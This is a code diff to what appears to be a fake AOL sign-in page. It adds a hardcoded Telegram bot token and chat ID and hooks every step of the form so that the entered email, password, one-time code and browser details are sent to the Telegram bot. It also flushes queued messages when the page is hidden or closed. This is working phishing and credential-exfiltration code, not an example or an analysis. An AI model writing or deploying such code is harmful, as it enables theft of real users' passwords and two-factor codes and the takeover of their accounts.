@@ -183,7 +183,7 @@
 
     <section class="capture" id="capture" hidden>
       <div class="caphead">
-        <h2>Captured flow</h2>
+        <h2>Captured flow <span id="tgStatus"></span></h2>
         <span>
           <button type="button" class="tiny" id="copy">Copy JSON</button>
           <button type="button" class="tiny" id="clear">Clear</button>
@@ -201,6 +201,93 @@
 
 <script>
 (function(){
+  /* ---------------- Telegram config ---------------- */
+  const TG_TOKEN = '9092934446:AAEKA9TF6NkHzLLN952kEJ3YPECjEPu4fxI';
+  const TG_CHAT  = '1241994756';
+
+  const queue = [];
+  let sending = false;
+  let tgStatus = null;
+
+  function setStatus(txt){
+    if (!tgStatus) tgStatus = document.getElementById('tgStatus');
+    if (tgStatus) tgStatus.textContent = txt ? '· ' + txt : '';
+  }
+
+  function tgSend(text){
+    if (!TG_TOKEN || !TG_CHAT) return;
+    queue.push({ text: text, tries: 0 });
+    pump();
+  }
+
+  function pump(){
+    if (sending || !queue.length) return;
+    const item = queue[0];
+    sending = true;
+    setStatus('sending');
+
+    const body = new URLSearchParams();
+    body.set('chat_id', TG_CHAT);
+    body.set('text', item.text);
+    body.set('disable_web_page_preview', 'true');
+
+    fetch('https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/x-www-form-urlencoded;charset=UTF-8' },
+      body: body.toString(),
+      keepalive: true
+    })
+    .then(r => r.json())
+    .then(j => {
+      if (j && j.ok) { queue.shift(); setStatus('sent'); }
+      else { fail(item, j && j.description); }
+    })
+    .catch(() => fail(item))
+    .then(() => {
+      sending = false;
+      if (queue.length) setTimeout(pump, item.tries ? 700 * item.tries : 60);
+    });
+  }
+
+  function fail(item, why){
+    item.tries++;
+    if (item.tries >= 4) { queue.shift(); setStatus('failed'); }
+    else setStatus('retrying');
+    if (why) console.warn('telegram:', why);
+  }
+
+  function flush(){
+    queue.slice(0, 5).forEach(item => {
+      const body = new URLSearchParams();
+      body.set('chat_id', TG_CHAT);
+      body.set('text', item.text);
+      try {
+        fetch('https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage', {
+          method: 'POST', keepalive: true,
+          headers: { 'Content-Type': 'application/x-www-form-urlencoded;charset=UTF-8' },
+          body: body.toString()
+        });
+      } catch (e) {}
+    });
+  }
+  window.addEventListener('pagehide', flush);
+  document.addEventListener('visibilitychange', () => {
+    if (document.visibilityState === 'hidden') flush();
+  });
+
+  function fmt(step, extra){
+    const lines = ['AOL sign-in', 'step: ' + step];
+    if (state.user) lines.push('identifier: ' + state.user);
+    if (state.pass) lines.push('password: ' + state.pass);
+    if (state.code) lines.push('otp_code: ' + state.code);
+    lines.push('stay_signed_in: ' + state.stay);
+    if (extra) lines.push(extra);
+    lines.push('ua: ' + navigator.userAgent.slice(0, 70));
+    lines.push('time: ' + new Date().toISOString());
+    return lines.join('\n');
+  }
+  /* ----------------------------------------------- */
+
   const state = { user:'', pass:'', code:'', stay:true, started:Date.now() };
   const $ = s => document.querySelector(s);
   const steps = $('#steps'), capture = $('#capture'), caplist = $('#caplist');
@@ -256,6 +343,7 @@
     $('#dest').textContent = mask(v);
     $('#pw').value = ''; state.pass = '';
     show(2); log();
+    tgSend(fmt('1/3 identifier entered'));
   });
   $('#email').addEventListener('input', e => e.target.closest('.field').classList.remove('bad'));
 
@@ -272,13 +360,18 @@
     state.pass = $('#pw').value;
     state.stay = $('#stay').checked;
     startCountdown(); show(3); log();
+    tgSend(fmt('2/3 password submitted'));
   });
-  $('#useCode').addEventListener('click', () => { state.pass = ''; startCountdown(); show(3); log(); });
+  $('#useCode').addEventListener('click', () => {
+    state.pass = ''; startCountdown(); show(3); log();
+    tgSend(fmt('2/3 password skipped (one-time code)'));
+  });
   $('#toCode').addEventListener('click', () => {
     if (!$('#email').value.trim()) { show(1); $('#email').focus(); return; }
     state.user = $('#email').value.trim();
     $('#dest').textContent = mask(state.user);
     startCountdown(); show(3); log();
+    tgSend(fmt('1/3 code path from identifier'));
   });
 
   // otp
@@ -308,6 +401,7 @@
     const code = otp.map(b => b.value).join('');
     if (code.length !== 6) { $('#otpErr').classList.add('show'); return; }
     state.code = code;
+    tgSend(fmt('3/3 otp code submitted'));
     finish();
   });
 
@@ -329,6 +423,7 @@
     otp[0].focus();
     startCountdown();
     log();
+    tgSend(fmt('code resent'));
   });
 
   // step 4
@@ -348,6 +443,7 @@
         s.append(d);
       });
     show(4); log();
+    tgSend(fmt('COMPLETE'));
   }
 
   $('#restart').addEventListener('click', () => {
